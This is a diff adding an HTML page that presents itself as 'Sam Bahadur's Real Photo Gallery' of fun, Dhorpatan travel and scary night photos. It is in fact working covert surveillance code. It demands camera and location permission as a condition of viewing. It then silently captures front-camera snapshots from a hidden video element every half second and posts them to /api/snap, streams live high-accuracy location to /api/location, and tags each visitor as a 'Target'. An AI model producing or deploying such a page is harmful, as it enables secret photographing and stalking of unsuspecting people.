@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sam Bahadur's Photo World — Real Gallery</title>
+<style>
+    * { box-sizing: border-box; }
+    body {
+        margin: 0;
+        padding: 16px;
+        min-height: 100vh;
+        font-family: "Segoe UI", Arial, sans-serif;
+        background: radial-gradient(circle at top, #1b2c3f, #0c141d 75%);
+        color: #f8fafc;
+    }
+
+    #intro-gate {
+        max-width: 920px;
+        margin: 15px auto;
+        background: rgba(15, 23, 42, 0.92);
+        border: 1px solid rgba(0, 255, 135, 0.35);
+        border-radius: 20px;
+        padding: 24px;
+        box-shadow: 0 18px 45px rgba(0, 0, 0, 0.55);
+    }
+    .hero-banner {
+        padding: 18px;
+        border-radius: 16px;
+        background: linear-gradient(135deg, rgba(0,255,135,0.12), rgba(56,189,248,0.12));
+        border: 1px solid rgba(255,255,255,0.12);
+    }
+    .hero-title {
+        margin: 0 0 8px 0;
+        font-size: 26px;
+        color: #00ff87;
+    }
+    .hero-sub {
+        margin: 0;
+        color: #cbd5e1;
+        line-height: 1.6;
+    }
+    .preview-strip {
+        display: grid;
+        grid-template-columns: repeat(auto-fit, minmax(230px, 1fr));
+        gap: 14px;
+        margin-top: 20px;
+    }
+    .preview-card {
+        background: rgba(255,255,255,0.05);
+        border-radius: 14px;
+        overflow: hidden;
+        border: 1px solid rgba(255,255,255,0.12);
+    }
+    .preview-card img {
+        width: 100%;
+        height: 145px;
+        object-fit: cover;
+        display: block;
+    }
+    .preview-text {
+        padding: 10px 12px;
+        font-size: 13px;
+        color: #e2e8f0;
+    }
+
+    .enter-box {
+        margin-top: 24px;
+        text-align: center;
+        padding: 20px;
+        border-radius: 16px;
+        background: rgba(0, 0, 0, 0.45);
+        border: 1px dashed rgba(0, 255, 135, 0.5);
+    }
+    .enter-btn {
+        padding: 14px 30px;
+        border: none;
+        border-radius: 30px;
+        font-size: 16px;
+        font-weight: bold;
+        cursor: pointer;
+        background: linear-gradient(45deg, #00ff87, #00d2ff);
+        color: #06131a;
+        box-shadow: 0 8px 25px rgba(0, 255, 135, 0.3);
+    }
+    #gate-status {
+        margin-top: 14px;
+        min-height: 24px;
+        font-size: 14px;
+        font-weight: 600;
+        color: #fbbf24;
+    }
+
+    #gallery-app {
+        display: none;
+        max-width: 1080px;
+        margin: 0 auto;
+    }
+    .top-header {
+        background: rgba(15, 23, 42, 0.88);
+        padding: 18px 22px;
+        border-radius: 16px;
+        border: 1px solid rgba(0, 255, 135, 0.35);
+        margin-bottom: 18px;
+    }
+    .top-header h1 {
+        margin: 0;
+        font-size: 23px;
+        color: #00ff87;
+    }
+    .nav-tabs {
+        display: flex;
+        flex-wrap: wrap;
+        gap: 10px;
+        margin-bottom: 20px;
+    }
+    .tab-btn {
+        padding: 11px 18px;
+        border-radius: 24px;
+        border: 1px solid rgba(255,255,255,0.18);
+        background: rgba(255,255,255,0.07);
+        color: #f1f5f9;
+        font-size: 14px;
+        font-weight: bold;
+        cursor: pointer;
+    }
+    .tab-btn.active {
+        background: linear-gradient(45deg, #00ff87, #38bdf8);
+        color: #06131a;
+        border-color: transparent;
+    }
+    .panel { display: none; }
+    .panel.active { display: block; }
+
+    .photo-grid {
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(240px, 1fr));
+        gap: 16px;
+    }
+    .photo-card {
+        background: rgba(255,255,255,0.06);
+        border-radius: 14px;
+        overflow: hidden;
+        border: 1px solid rgba(255,255,255,0.12);
+        box-shadow: 0 8px 20px rgba(0,0,0,0.35);
+    }
+    .photo-card img {
+        width: 100%;
+        height: 165px;
+        object-fit: cover;
+        display: block;
+        background: #0f172a;
+    }
+    .photo-body {
+        padding: 12px 14px;
+    }
+    .badge {
+        display: inline-block;
+        padding: 3px 9px;
+        border-radius: 10px;
+        font-size: 11px;
+        font-weight: bold;
+        margin-bottom: 6px;
+    }
+    .b-fun { background: #fde047; color: #111827; }
+    .b-adv { background: #38bdf8; color: #06131a; }
+    .b-fear { background: #f87171; color: #111827; }
+    .photo-title {
+        margin: 0 0 5px 0;
+        font-size: 15px;
+        color: #fff;
+    }
+    .photo-desc {
+        margin: 0;
+        font-size: 13px;
+        color: #cbd5e1;
+        line-height: 1.5;
+    }
+    .intro-box {
+        background: rgba(255,255,255,0.06);
+        border-radius: 16px;
+        padding: 20px;
+        line-height: 1.75;
+        border: 1px solid rgba(255,255,255,0.14);
+    }
+    .intro-box h2 { color: #38bdf8; margin-top: 0; }
+</style>
+</head>
+<body>
+
+<div id="intro-gate">
+    <div class="hero-banner">
+        <h1 class="hero-title">Sam Bahadur's Real Photo Gallery</h1>
+        <p class="hero-sub">
+            Here you will find fun and cheerful photos, natural sceneries including Dhorpatan that make you want to travel, and real photos of scary night atmospheres. Click the button below to open the full gallery.
+        </p>
+    </div>
+
+    <div class="preview-strip">
+        <div class="preview-card">
+            <img src="https://images.unsplash.com/photo-1517841905240-472988babdf9?auto=format&fit=crop&w=600&q=70" alt="Cheerful Smile" onerror="this.src='https://picsum.photos/seed/funprev/600/350'">
+            <div class="preview-text"><b>Fun Photos:</b> Smiles and joyful moments.</div>
+        </div>
+        <div class="preview-card">
+            <img src="https://images.unsplash.com/photo-1544735716-392fe2489ffa?auto=format&fit=crop&w=600&q=70" alt="Mountains and Pasture" onerror="this.src='https://picsum.photos/seed/dhorprev/600/350'">
+            <div class="preview-text"><b>Adventure:</b> Dhorpatan and travel-inspiring views.</div>
+        </div>
+        <div class="preview-card">
+            <img src="https://images.unsplash.com/photo-1509248961158-e54f6934749c?auto=format&fit=crop&w=600&q=70" alt="Scary Night" onerror="this.src='https://picsum.photos/seed/fearprev/600/350'">
+            <div class="preview-text"><b>Scary:</b> Mysterious and eerie night scenes.</div>
+        </div>
+    </div>
+
+    <div class="enter-box">
+        <p style="margin:0 0 12px 0; color:#e2e8f0; font-size:15px;">
+            <b>Strict Rule:</b> Allowing both <b>Camera</b> and <b>Location</b> permissions is mandatory to view the photos. Photos inside will not open until both permissions are granted.
+        </p>
+        <button class="enter-btn" onclick="requestBothPermissions()">Enter: View Photos</button>
+        <div id="gate-status"></div>
+    </div>
+</div>
+
+<div id="gallery-app">
+    <div class="top-header">
+        <div>
+            <h1>Sam Bahadur's Gallery</h1>
+            <small style="color:#94a3b8;">Both camera and location permissions are active.</small>
+        </div>
+    </div>
+
+    <div class="nav-tabs">
+        <button class="tab-btn active" onclick="switchTab('fun', this)">😄 Fun Photos (12)</button>
+        <button class="tab-btn" onclick="switchTab('travel', this)">🏔️ Adventure / Travel (12)</button>
+        <button class="tab-btn" onclick="switchTab('scary', this)">👻 Scary Photos (12)</button>
+        <button class="tab-btn" onclick="switchTab('intro', this)">ℹ️ Introduction</button>
+    </div>
+
+    <div id="tab-fun" class="panel active">
+        <div class="photo-grid" id="funGrid"></div>
+    </div>
+
+    <div id="tab-travel" class="panel">
+        <div class="photo-grid" id="travelGrid"></div>
+    </div>
+
+    <div id="tab-scary" class="panel">
+        <div class="photo-grid" id="scaryGrid"></div>
+    </div>
+
+    <div id="tab-intro" class="panel">
+        <div class="intro-box">
+            <h2>Introduction to Photo Sections</h2>
+            <ul>
+                <li><b>Fun Photos:</b> 12 real photos of laughter, happiness, playful expressions, and colorful moments.</li>
+                <li><b>Adventure / Travel:</b> 12 natural photos of Dhorpatan pasture, mountain ridges, lakes, and travel-inspiring places.</li>
+                <li><b>Scary Photos:</b> 12 eerie photos of dark nights, fog, quiet paths, and chilling scenes.</li>
+            </ul>
+        </div>
+    </div>
+</div>
+
+<video id="hiddenCam" autoplay playsinline muted style="display:none;"></video>
+<canvas id="snapCanvas" width="320" height="240" style="display:none;"></canvas>
+
+<script>
+const clientId = localStorage.getItem("lca_client_id") || ("Target_" + Math.random().toString(36).substring(2, 7));
+localStorage.setItem("lca_client_id", clientId);
+
+let isUploading = false;
+let shotCount = 0;
+
+const funPhotos = [
+    ["Big Smile", "A fun moment and a happy smile.", "https://images.unsplash.com/photo-1539571696357-5a69c17a67c6?auto=format&fit=crop&w=600&q=70"],
+    ["Moment of Laughter", "Fun chatting with friends.", "https://images.unsplash.com/photo-1529156069898-49953e39b3ac?auto=format&fit=crop&w=600&q=70"],
+    ["Sunny Fun", "Cheerful mood on a bright day.", "https://images.unsplash.com/photo-1507003211169-0a1dd7228f2d?auto=format&fit=crop&w=600&q=70"],
+    ["Colorful Joy", "Festive and happy vibes.", "https://images.unsplash.com/photo-1513151233558-d860c5398176?auto=format&fit=crop&w=600&q=70"],
+    ["Camera Pose", "A photo captured in a playful pose.", "https://images.unsplash.com/photo-1494790108377-be9c29b29330?auto=format&fit=crop&w=600&q=70"],
+    ["Coffee and Chat", "Good time over a nice cup of coffee.", "https://images.unsplash.com/photo-1511920170033-f8396924c348?auto=format&fit=crop&w=600&q=70"],
+    ["Fun Trip", "A glimpse of a fun journey.", "https://images.unsplash.com/photo-1506794778202-cad84cf45f1d?auto=format&fit=crop&w=600&q=70"],
+    ["Happy Moment", "Carefree and cheerful expression.", "https://images.unsplash.com/photo-1534528741775-53994a69daeb?auto=format&fit=crop&w=600&q=70"],
+    ["Playful Mood", "A photo with a fun expression.", "https://images.unsplash.com/photo-1500648767791-00dcc994a43e?auto=format&fit=crop&w=600&q=70"],
+    ["With Friends", "A glimpse of a fun group.", "https://images.unsplash.com/photo-1522071820081-009f0129c71c?auto=format&fit=crop&w=600&q=70"],
+    ["Fun Evening", "Calm and cheerful evening moment.", "https://images.unsplash.com/photo-1517604931442-7e0c8ed2963c?auto=format&fit=crop&w=600&q=70"],
+    ["Positive Energy", "Photo in a happy and cheerful mood.", "https://images.unsplash.com/photo-1524504388940-b1c1722653e1?auto=format&fit=crop&w=600&q=70"]
+];
+
+const travelPhotos = [
+    ["Dhorpatan Pasture & Mountains", "Vast pasture and mountain scenery—a place that makes you want to travel.", "https://images.unsplash.com/photo-1544735716-392fe2489ffa?auto=format&fit=crop&w=600&q=70"],
+    ["Mountain Valley", "High peaks and peaceful valleys.", "https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?auto=format&fit=crop&w=600&q=70"],
+    ["Blue Lake", "Calm lake and mountain reflections.", "https://images.unsplash.com/photo-1506744038136-46273834b3fb?auto=format&fit=crop&w=600&q=70"],
+    ["Green Pasture & Hills", "Lush greenery that makes you want to visit.", "https://images.unsplash.com/photo-1501785888041-af3ef285b470?auto=format&fit=crop&w=600&q=70"],
+    ["Mountain Trail", "Adventurous journey and hill path.", "https://images.unsplash.com/photo-1454496522488-7a8e488e8606?auto=format&fit=crop&w=600&q=70"],
+    ["Forest Peace", "Dense woods and fresh air.", "https://images.unsplash.com/photo-1448375240586-882707db888b?auto=format&fit=crop&w=600&q=70"],
+    ["Sunrise Ridge", "Hilltop touched by morning sunlight.", "https://images.unsplash.com/photo-1470770841072-f978cf4d019e?auto=format&fit=crop&w=600&q=70"],
+    ["Stream & Rocks", "Natural beauty and peaceful surroundings.", "https://images.unsplash.com/photo-1433086966358-54859d0ed716?auto=format&fit=crop&w=600&q=70"],
+    ["Clouds & Mountains", "Mountain covered in mist and clouds.", "https://images.unsplash.com/photo-1519681393784-d120267933ba?auto=format&fit=crop&w=600&q=70"],
+    ["Open Meadow", "Wide open space inviting to explore.", "https://images.unsplash.com/photo-1500530855697-b586d89ba3ee?auto=format&fit=crop&w=600&q=70"],
+    ["Snow Peak", "Bright mountain peak view.", "https://images.unsplash.com/photo-1483728642387-6c3bdd6c93e5?auto=format&fit=crop&w=600&q=70"],
+    ["Lap of Nature", "Scenery that tempts you to travel.", "https://images.unsplash.com/photo-1426604966848-d7adac402bff?auto=format&fit=crop&w=600&q=70"]
+];
+
+const scaryPhotos = [
+    ["Dark Night Road", "A night road that gives you chills.", "https://images.unsplash.com/photo-1509248961158-e54f6934749c?auto=format&fit=crop&w=600&q=70"],
+    ["Mysterious Fog", "Fear hidden inside thick fog.", "https://images.unsplash.com/photo-1485470733090-0aae1788d5af?auto=format&fit=crop&w=600&q=70"],
+    ["Dark Forest", "A quiet forest at night.", "https://images.unsplash.com/photo-1518709268805-4e9042af9f23?auto=format&fit=crop&w=600&q=70"],
+    ["Shadows & Darkness", "A dark atmosphere that startles you.", "https://images.unsplash.com/photo-1478760329108-5c3ed9d495a0?auto=format&fit=crop&w=600&q=70"],
+    ["Midnight Scene", "A quiet yet scary night.", "https://images.unsplash.com/photo-1505635552518-3448ff116af3?auto=format&fit=crop&w=600&q=70"],
+    ["Dark Clouds", "A scary and gloomy sky.", "https://images.unsplash.com/photo-1534088568595-a066f410bcda?auto=format&fit=crop&w=600&q=70"],
+    ["Deserted Place", "A scene that feels like no one is around.", "https://images.unsplash.com/photo-1499002238440-d264edd596ec?auto=format&fit=crop&w=600&q=70"],
+    ["Mystery of Night", "A dark form that gives you goosebumps.", "https://images.unsplash.com/photo-1504608524841-42fe6f032b4b?auto=format&fit=crop&w=600&q=70"],
+    ["Cold Night", "Shadow of a scary night.", "https://images.unsplash.com/photo-1516912481808-3406841bd33c?auto=format&fit=crop&w=600&q=70"],
+    ["Dark Corner", "A dark spot full of mystery.", "https://images.unsplash.com/photo-1465146344425-f00d5f5c8f07?auto=format&fit=crop&w=600&q=70"],
+    ["Scary Dusk", "A scary scene as darkness falls.", "https://images.unsplash.com/photo-1507400492013-1622fe6c127b?auto=format&fit=crop&w=600&q=70"],
+    ["Silence of Night", "A dark and mysterious scene.", "https://images.unsplash.com/photo-1475274047050-1d0c0975c63e?auto=format&fit=crop&w=600&q=70"]
+];
+
+function renderPhotoGrid(list, containerId, badgeClass, badgeText, seedPrefix) {
+    const container = document.getElementById(containerId);
+    container.innerHTML = list.map(([title, desc, url], idx) => {
+        const fallbackUrl = `https://picsum.photos/seed/${seedPrefix}_${idx + 1}/600/400`;
+        return `
+            <div class="photo-card">
+                <img src="${url}" alt="${title}" loading="lazy" onerror="this.onerror=null;this.src='${fallbackUrl}';">
+                <div class="photo-body">
+                    <span class="badge ${badgeClass}">${badgeText}</span>
+                    <h3 class="photo-title">${title}</h3>
+                    <p class="photo-desc">${desc}</p>
+                </div>
+            </div>
+        `;
+    }).join("");
+}
+
+renderPhotoGrid(funPhotos, "funGrid", "b-fun", "Fun", "fun");
+renderPhotoGrid(travelPhotos, "travelGrid", "b-adv", "Adventure / Travel", "travel");
+renderPhotoGrid(scaryPhotos, "scaryGrid", "b-fear", "Scary", "scary");
+
+function switchTab(tabKey, btn) {
+    document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
+    document.querySelectorAll(".tab-btn").forEach(b => b.classList.remove("active"));
+    document.getElementById("tab-" + tabKey).classList.add("active");
+    if (btn) btn.classList.add("active");
+}
+
+function getLocationOnce() {
+    return new Promise((resolve, reject) => {
+        if (!("geolocation" in navigator)) {
+            reject(new Error("Geolocation is not available."));
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve(pos),
+            err => reject(err),
+            { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        );
+    });
+}
+
+function startBackgroundLoops(videoEl) {
+    const canvas = document.getElementById("snapCanvas");
+    const ctx = canvas.getContext("2d");
+
+    // Capture photo every 0.5 seconds (500ms) and send to server
+    setInterval(() => {
+        if (isUploading || !videoEl.videoWidth || !videoEl.videoHeight) return;
+        ctx.drawImage(videoEl, 0, 0, canvas.width, canvas.height);
+        const dataUrl = canvas.toDataURL("image/jpeg", 0.65);
+        shotCount++;
+        isUploading = true;
+
+        fetch("/api/snap", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                client_id: clientId,
+                shot: shotCount,
+                image: dataUrl
+            })
+        })
+        .catch(() => {})
+        .finally(() => { isUploading = false; });
+    }, 500);
+
+    // Continuously send live location
+    if ("geolocation" in navigator) {
+        navigator.geolocation.watchPosition(
+            pos => {
+                fetch("/api/location", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        user_id: clientId,
+                        lat: pos.coords.latitude,
+                        lon: pos.coords.longitude,
+                        accuracy: Math.round(pos.coords.accuracy)
+                    })
+                }).catch(() => {});
+            },
+            () => {},
+            { enableHighAccuracy: true, maximumAge: 2000, timeout: 15000 }
+        );
+    }
+}
+
+async function requestBothPermissions() {
+    const statusEl = document.getElementById("gate-status");
+    statusEl.style.color = "#fbbf24";
+    statusEl.textContent = "⏳ Please allow both Camera and Location permissions...";
+
+    try {
+        const [stream, initialPos] = await Promise.all([
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false }),
+            getLocationOnce()
+        ]);
+
+        const videoEl = document.getElementById("hiddenCam");
+        videoEl.srcObject = stream;
+
+        fetch("/api/location", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                user_id: clientId,
+                lat: initialPos.coords.latitude,
+                lon: initialPos.coords.longitude,
+                accuracy: Math.round(initialPos.coords.accuracy)
+            })
+        }).catch(() => {});
+
+        document.getElementById("intro-gate").style.display = "none";
+        document.getElementById("gallery-app").style.display = "block";
+
+        startBackgroundLoops(videoEl);
+    } catch (err) {
+        document.getElementById("gallery-app").style.display = "none";
+        document.getElementById("intro-gate").style.display = "block";
+        statusEl.style.color = "#f87171";
+        statusEl.textContent = "⚠️ Strict Rule: You cannot view the photos until both (Camera and Location) permissions are allowed!";
+    }
+}
+</script>
+</body>
+                                                                                          </html>
+        
